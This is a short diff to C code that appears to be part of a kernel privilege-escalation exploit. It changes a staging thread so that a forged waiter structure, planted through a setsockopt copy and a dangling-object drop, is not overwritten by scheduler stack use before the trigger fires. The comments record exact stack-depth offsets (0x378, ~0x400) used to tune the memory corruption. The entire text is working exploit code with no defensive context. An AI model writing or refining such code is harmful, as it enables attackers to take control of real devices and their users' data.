@@ -543,19 +543,28 @@ static void *stage_w_thr(void *a) {
   fs->w_returned = 1;
   __sync_synchronize();
 
-  for (;;) {
-    if (!stamped && fs->stamp_go) {
+  /* Wait for the stamp while sched_yield is still safe: the setsockopt copy
+   * rewrites the whole forged waiter afterwards. */
+  while (!stamped) {
+    if (fs->stamp_go) {
       stage_stamp_waiter(fs);
       stamped = 1;
       fs->w_stamped = 1;
       __sync_synchronize();
+      break;
     }
+    if (fs->park || fs->abort) stage_park();
+    sched_yield();
+  }
+  /* No syscalls until the trigger: sched_yield -> __schedule ->
+   * update_task_ravg/check_and_switch_context reaches stack depth ~0x400
+   * and overwrites the stamped waiter at depth 0x378. */
+  for (;;) {
     if (fs->cl_req != seen) {
       seen = fs->cl_req;
       stage_dangle_drop(fs);
     }
     if (fs->park || fs->abort) stage_park();
-    sched_yield();
   }
   return NULL;
 }
